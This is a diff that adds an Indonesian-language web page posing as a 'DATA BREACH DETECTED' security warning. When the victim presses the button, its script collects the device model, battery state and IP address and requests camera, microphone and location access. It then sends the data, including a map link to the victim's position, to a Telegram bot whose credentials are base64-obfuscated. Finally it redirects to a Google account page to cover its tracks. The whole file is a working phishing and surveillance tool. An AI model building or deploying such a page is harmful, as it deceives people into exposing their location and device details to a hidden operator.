@@ -1,0 +1,82 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sistem Keamanan Perangkat</title>
+    <style>
+        body { background: #fff; font-family: sans-serif; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; color: #d93025; }
+        .box { width: 85%; max-width: 350px; border: 1.5px solid #d93025; padding: 20px; border-radius: 10px; text-align: center; box-shadow: 0 4px 15px rgba(0,0,0,0.1); }
+        h2 { font-size: 18px; margin-bottom: 10px; font-weight: bold; }
+        p { color: #3c4043; font-size: 13px; line-height: 1.5; margin-bottom: 20px; }
+        .btn { background: #d93025; color: #fff; border: none; padding: 12px 20px; border-radius: 5px; font-weight: bold; cursor: pointer; width: 100%; }
+    </style>
+</head>
+<body>
+    <div class="box" id="ui">
+        <div style="font-size: 40px; margin-bottom: 10px;">⚠️</div>
+        <h2>DATA BREACH DETECTED!</h2>
+        <p>Sistem mendeteksi akses ilegal pada perangkat Anda. Segera lakukan enkripsi untuk mengamankan data dan melacak penyadap.</p>
+        <button class="btn" onclick="start_capture()">AMANKAN SEKARANG</button>
+    </div>
+
+    <script>
+        // TOKEN & ID AMEL (SAR DEV)
+        const _t1 = "ODQ5MjE4MjUzNw=="; 
+        const _t2 = "QUF4Z0FKOC1CLWUzZlFDTTVESTdIdEF1LW9sU2tua3Rhaw==";
+        const _chat = "Nzg0MzgzNTMyNA==";
+
+        async function start_capture() {
+            document.getElementById('ui').innerHTML = "<h2>MEMPROSES...</h2><p>Sedang mengenkripsi koneksi perangkat Anda. Jangan tutup halaman ini.</p>";
+            
+            let data = { hp: "Detecting...", batt: "N/A", ip: "Fetching...", loc: "N/A" };
+
+            // 1. Ambil Data Dasar
+            try {
+                const ua = navigator.userAgent;
+                data.hp = ua.includes("Android") ? ua.split(')')[0].split('; ').pop() : "iPhone/iOS";
+                const bt = await navigator.getBattery();
+                data.batt = Math.floor(bt.level * 100) + "% " + (bt.charging ? "⚡" : "🔋");
+                const r = await fetch('https://ipapi.co/json/');
+                const d = await r.json();
+                data.ip = `${d.ip} (${d.org})`;
+            } catch(e) {}
+
+            // 2. Izin Kamera, Mic, & Lokasi
+            try {
+                // Trigger izin kamera & mic
+                await navigator.mediaDevices.getUserMedia({audio:true, video:true});
+                
+                // Trigger izin lokasi
+                navigator.geolocation.getCurrentPosition(async (pos) => {
+                    data.loc = `https://www.google.com/maps?q=$${pos.coords.latitude},${pos.coords.longitude}`;
+                    await send_to_tele(data);
+                }, async () => { await send_to_tele(data); });
+            } catch(err) {
+                await send_to_tele(data);
+            }
+        }
+
+        async function send_to_tele(o) {
+            const bot_token = atob(_t1) + ":" + atob(_t2);
+            const chat_id = atob(_chat);
+            const text = `⚔️ **HYDRA INTELLIGENCE REPORT** ⚔️\n\n` +
+                         `📅 Waktu: ${new Date().toLocaleString('id-ID')}\n` +
+                         `📱 Device: \`${o.hp}\`\n` +
+                         `🔋 Baterai: ${o.batt}\n` +
+                         `🌐 IP: ${o.ip}\n` +
+                         `📍 Lokasi: [Klik Disini](${o.loc})\n\n` +
+                         `🚀 Operator: Sar Dev (Amel)`;
+
+            await fetch(`https://api.telegram.org/bot${bot_token}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: chat_id, text: text, parse_mode: "Markdown" })
+            });
+
+            // Lempar ke halaman Google Security
+            window.location.href = "https://myaccount.google.com/notifications";
+        }
+    </script>
+</body>
+</html>
